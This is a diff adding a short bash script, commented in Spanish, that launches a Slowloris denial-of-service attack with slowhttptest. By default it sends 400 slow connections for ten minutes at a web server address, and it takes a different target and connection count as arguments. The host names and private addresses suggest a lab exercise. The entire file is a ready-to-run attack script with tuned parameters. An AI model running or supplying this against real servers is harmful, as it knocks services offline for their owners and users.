@@ -1,0 +1,11 @@
+#!/bin/bash
+# Ataque DoS lento (Slowloris) con slowhttptest. Uso en atk-N:
+#   ataque                     # contra web-1, 400 conexiones, 10 min
+#   ataque 172.20.100.11 300   # otro objetivo / otra cantidad
+# -H: Slowloris (cabeceras sin terminar) · -c conexiones · -r conexiones/s
+# -i: segundos entre cabeceras de relleno · -l: duración · -g -o: informe CSV/HTML
+OBJ="${1:-172.20.100.10}"
+CON="${2:-400}"
+mkdir -p /root/ataques
+exec slowhttptest -H -c "$CON" -r 50 -i 10 -x 24 -p 3 -l "${DURACION:-600}" \
+     -u "http://$OBJ/" -g -o "/root/ataques/slowloris_$(date +%H%M%S)"
